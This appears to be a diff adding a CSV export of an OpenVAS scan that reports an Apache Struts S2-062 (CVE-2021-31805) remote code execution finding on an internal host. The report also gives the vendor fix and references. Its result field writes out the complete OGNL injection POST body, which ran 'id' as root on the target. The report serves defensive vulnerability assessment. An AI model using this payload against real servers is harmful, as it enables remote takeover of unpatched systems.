@@ -1,0 +1,27 @@
+IP,Hostname,Port,Port Protocol,CVSS,Severity,QoD,Solution Type,NVT Name,Summary,Specific Result,NVT OID,CVEs,Task ID,Task Name,Timestamp,Result ID,Impact,Solution,Affected Software/OS,Vulnerability Insight,Vulnerability Detection Method,Product Detection Result,BIDs,CERTs,Other References
+192.168.20.58,fedora,8080,tcp,9.8,Critical,100,VendorFix,Apache Struts Security Update (S2-062) - Active Check,"Apache Struts is prone to a remote code execution (RCE)
+  vulnerability.","By doing the following HTTP request:
+
+Affected URL               : http://fedora:8080/.action
+HTTP ""Content-Type"" header : multipart/form-data; boundary=------------------------OpenVASVT
+HTTP ""POST"" body           : --------------------------OpenVASVT<newline>Content-Disposition: form-data; name=""id""<newline>%{<newline>(#request.map=#@org.apache.commons.collections.BeanMap@{}).toString().substring(0,0) +<newline>(#request.map.setBean(#request.get('struts.valueStack')) == true).toString().substring(0,0) +<newline>(#request.map2=#@org.apache.commons.collections.BeanMap@{}).toString().substring(0,0) +<newline>(#request.map2.setBean(#request.get('map').get('context')) == true).toString().substring(0,0) +<newline>(#request.map3=#@org.apache.commons.collections.BeanMap@{}).toString().substring(0,0) +<newline>(#request.map3.setBean(#request.get('map2').get('memberAccess')) == true).toString().substring(0,0) +<newline>(#request.get('map3').put('excludedPackageNames',#@org.apache.commons.collections.BeanMap@{}.keySet()) == true).toString().substring(0,0) +<newline>(#request.get('map3').put('excludedClasses',#@org.apache.commons.collections.BeanMap@{}.keySet()) == true).toString().substring(0,0) +<newline>(#application.get('org.apache.tomcat.InstanceManager').newInstance('freemarker.template.utility.Execute').exec({'id'}))<newline>}<newline>--------------------------OpenVASVT--
+HTTP Method                : POST
+
+it was possible to execute the ""id"" command on the target host.
+
+Result:
+
+<a id=""uid=0(root) gid=0(root) groups=0(root)
+
+",1.3.6.1.4.1.25623.1.0.148043,CVE-2021-31805,d2b20ac5-3610-43d6-b83d-1f3aa7048376,self-scan,2026-12-17T11:01:02Z,b3685400-d128-48cd-a082-8f1423002a80,,"Avoid using forced OGNL evaluation on untrusted user input,
+  and/or upgrade to Struts 2.5.30 or greater which checks if expression evaluation won't lead to the
+  double evaluation.","Apache Struts version 2.0.0 through 2.5.29 if forced OGNL
+  evaluation is applied on untrusted user input in the application.","The fix issued for CVE-2020-17530 (S2-061) was incomplete. Still
+  some of the tag's attributes could perform a double evaluation if a developer applied forced OGNL
+  evaluation by using the %{...} syntax. Using forced OGNL evaluation on untrusted user input can
+  lead to a Remote Code Execution and security degradation.","Sends a crafted HTTP POST request and checks the response.
+Details:
+Apache Struts Security Update (S2-062) - Active Check
+(OID: 1.3.6.1.4.1.25623.1.0.148043)
+Version used: 2026-01-16T05:47:38Z
+",,,"DFN-CERT-2022-1609,WID-SEC-2023-0130,WID-SEC-2022-1767,WID-SEC-2022-1081,WID-SEC-2022-0815,WID-SEC-2022-0735,WID-SEC-2022-0477,CB-K22/0426",
